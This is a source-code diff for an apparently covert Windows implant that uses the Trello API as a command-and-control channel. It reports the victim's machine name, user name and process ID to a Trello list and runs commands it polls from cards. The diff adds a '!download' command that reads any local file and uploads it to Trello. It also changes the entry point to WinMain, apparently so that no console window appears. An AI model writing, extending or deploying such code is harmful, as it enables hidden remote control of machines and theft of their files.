@@ -11,6 +11,7 @@
 #include <iostream>
 #include <vector>
 #include <string>
+#include <cstdint>
 #include <windows.h>
 #include <atomic>
 
@@ -178,57 +179,53 @@ std::string GetPID() {
     return std::to_string(GetCurrentProcessId());
 }
 
+std::string PostSystemConfig(const std::string& sysName,
+                             const std::string& userName,
+                             const std::string& pid) {
+    std::string cardName = sysName + "|" + userName + "|" + pid;
+    std::string jsonBody =
+        "{\"idList\":\"" + JsonEscape(RESULTS_LIST_ID) +
+        "\",\"name\":\"" + JsonEscape(cardName) +
+        "\",\"desc\":\"\"}";
+
+    std::string urlPath = "/1/cards?key=" + API_KEY + "&token=" + TOKEN;
+    std::wstring wUrlPath(urlPath.begin(), urlPath.end());
+    std::string response = HttpPost(L"api.trello.com", wUrlPath.c_str(), jsonBody);
+
+    size_t pos = response.find("\"id\":\"");
+    if (pos != std::string::npos) {
+        pos += 6;
+        size_t end = response.find("\"", pos);
+        if (end != std::string::npos)
+            return response.substr(pos, end - pos);
+    }
+    return "";
+}
+
+// ------------------------------------------------------------
+// File download (!download command)
+// ------------------------------------------------------------
 static std::string TrimPath(const std::string& path) {
-    size_t first = path.find_first_not_of(" \t\n\r\"'");
-    if (first == std::string::npos) return "";
-    size_t last = path.find_last_not_of(" \t\n\r\"'");
-    return path.substr(first, (last - first + 1));
+    size_t start = path.find_first_not_of(" \t");
+    if (start == std::string::npos) return "";
+    size_t end = path.find_last_not_of(" \t");
+    std::string trimmed = path.substr(start, end - start + 1);
+    if (trimmed.size() >= 2 && trimmed.front() == '"' && trimmed.back() == '"')
+        return trimmed.substr(1, trimmed.size() - 2);
+    return trimmed;
 }
 
 static std::string BaseName(const std::string& path) {
-    size_t pos = path.find_last_of("/\\");
-    if (pos == std::string::npos) return path;
-    return path.substr(pos + 1);
+    size_t slash = path.find_last_of("\\/");
+    return (slash != std::string::npos) ? path.substr(slash + 1) : path;
 }
 
-
-// 5. Orchestration Function
-bool UploadFileToTrello(const std::string& filePath,
-    const std::string& cardId,
-    std::string& outAttachUrl,
-    std::string& outErrorMessage) {
-
-        FileReadResult fileRes = ReadLocalFile(filePath);
-        if (!fileRes.ok) {
-            outErrorMessage = "File Read Failed: " + fileRes.error;
-            return false;
-        }
-
-        std::wstring wServer = L"api.trello.com";
-        std::wstring wPath   = L"/1/cards/" + StringToWString(cardId) + 
-                L"/attachments?key=" + StringToWString(API_KEY) + 
-                L"&token=" + StringToWString(TOKEN);
-
-        std::string jsonResponse = HttpPostMultipart(
-            wServer.c_str(),
-            wPath.c_str(),
-            "file",
-            fileRes.fileName,
-            fileRes.data
-        );
-
-        if (jsonResponse.empty()) {
-            outErrorMessage = "WinHTTP POST request failed or returned empty response.";
-            return false;
-        }
-
-        if (!ExtractUrlFromJson(jsonResponse, outAttachUrl)) {
-            outErrorMessage = "Failed to parse URL from response: " + jsonResponse;
-            return false;
-        }
-
-    return true;
-}
+struct FileReadResult {
+    bool ok = false;
+    std::string error;
+    std::vector<uint8_t> data;
+    std::string fileName;
+};
 
 static FileReadResult ReadLocalFile(const std::string& path) {
     FileReadResult result;
@@ -283,79 +280,26 @@ static FileReadResult ReadLocalFile(const std::string& path) {
     return result;
 }
 
-std::string HttpPostMultipart(const wchar_t* server, const wchar_t* path,
-    const std::string& fieldName,
-    const std::string& fileName,
-    const std::vector<uint8_t>& data) {
-    
-    const std::string boundary = "----TrelloAgentBoundary7MA4YWxkTrZu0gW";
-
-    std::string headerPart =
-    "--" + boundary + "\r\n"
-    "Content-Disposition: form-data; name=\"" + fieldName +
-    "\"; filename=\"" + fileName + "\"\r\n"
-    "Content-Type: application/octet-stream\r\n\r\n";
-    std::string footerPart = "\r\n--" + boundary + "--\r\n";
-
-    std::vector<char> body;
-    body.reserve(headerPart.size() + data.size() + footerPart.size());
-    body.insert(body.end(), headerPart.begin(), headerPart.end());
-    body.insert(body.end(), data.begin(), data.end());
-    body.insert(body.end(), footerPart.begin(), footerPart.end());
-
-    WinHttpHandle session = WinHttpOpen(L"TrelloAgent/1.0",
-                WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
-                WINHTTP_NO_PROXY_NAME,
-                WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!session) return "";
-
-    WinHttpHandle connect = WinHttpConnect(session, server, INTERNET_DEFAULT_HTTPS_PORT, 0);
-    if (!connect) return "";
-
-    WinHttpHandle request = WinHttpOpenRequest(connect, L"POST", path,
-                        NULL, WINHTTP_NO_REFERER,
-                        WINHTTP_DEFAULT_ACCEPT_TYPES,
-                        WINHTTP_FLAG_SECURE);
-    if (!request) return "";
-
-    std::wstring contentType = L"Content-Type: multipart/form-data; boundary=" +
-    std::wstring(boundary.begin(), boundary.end()) + L"\r\n";
-
-    if (!WinHttpSendRequest(request, contentType.c_str(), -1,
-    body.data(), (DWORD)body.size(), (DWORD)body.size(), 0) ||
-    !WinHttpReceiveResponse(request, NULL))
-    return "";
-
-    std::string response;
-    DWORD bytesRead = 0;
-    char buffer[4096];
-    while (WinHttpReadData(request, buffer, sizeof(buffer), &bytesRead) && bytesRead > 0)
-    response.append(buffer, bytesRead);
-    return response;
-}
-
-
-std::string PostSystemConfig(const std::string& sysName,
-                             const std::string& userName,
-                             const std::string& pid) {
-    std::string cardName = sysName + "|" + userName + "|" + pid;
-    std::string jsonBody =
-        "{\"idList\":\"" + JsonEscape(RESULTS_LIST_ID) +
-        "\",\"name\":\"" + JsonEscape(cardName) +
-        "\",\"desc\":\"\"}";
-
-    std::string urlPath = "/1/cards?key=" + API_KEY + "&token=" + TOKEN;
-    std::wstring wUrlPath(urlPath.begin(), urlPath.end());
-    std::string response = HttpPost(L"api.trello.com", wUrlPath.c_str(), jsonBody);
-
-    size_t pos = response.find("\"id\":\"");
-    if (pos != std::string::npos) {
-        pos += 6;
-        size_t end = response.find("\"", pos);
-        if (end != std::string::npos)
-            return response.substr(pos, end - pos);
+static void HandleDownload(const std::string& filePath, const std::string& resListId) {
+    std::string command = "!download " + filePath;
+    FileReadResult file = ReadLocalFile(filePath);
+    if (!file.ok) {
+        PostResults(command, file.error, resListId);
+        return;
     }
-    return "";
+
+    std::string cardId = CreateTrelloCard(resListId, command.substr(0, 50));
+    if (cardId.empty()) {
+        PostResults(command, "Failed to create result card for upload.", resListId);
+        return;
+    }
+
+    std::string attachUrl;
+    if (!UploadCardAttachment(cardId, file.fileName, file.data, attachUrl)) {
+        PostResults(command, "Failed to upload attachment to Trello.", resListId);
+        return;
+    }
+    std::cout << "Attachment uploaded successfully." << std::endl;
 }
 
 // ------------------------------------------------------------
@@ -408,6 +352,10 @@ void CommandPollingLoop(const std::string& cmdListId, const std::string& resList
                 }
                 DeleteCommandCard(cmdId);
             }
+            else if (command.rfind("!download ", 0) == 0) {
+                HandleDownload(command.substr(10), resListId);
+                DeleteCommandCard(cmdId);
+            }
             else if (g_sessionActive) {
                 std::string result = FeedCommand(command);
                 DWORD exitCode;
@@ -439,7 +387,7 @@ void HeartbeatLoop(const std::string& statusCardId) {
 // ------------------------------------------------------------
 // Entry point
 // ------------------------------------------------------------
-int main() {
+int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance, LPSTR lpCmdLine, int nCmdShow) {
     std::string sysName  = GetSystemName();
     std::string userName = GetLocalUserName();
     std::string pid      = GetPID();
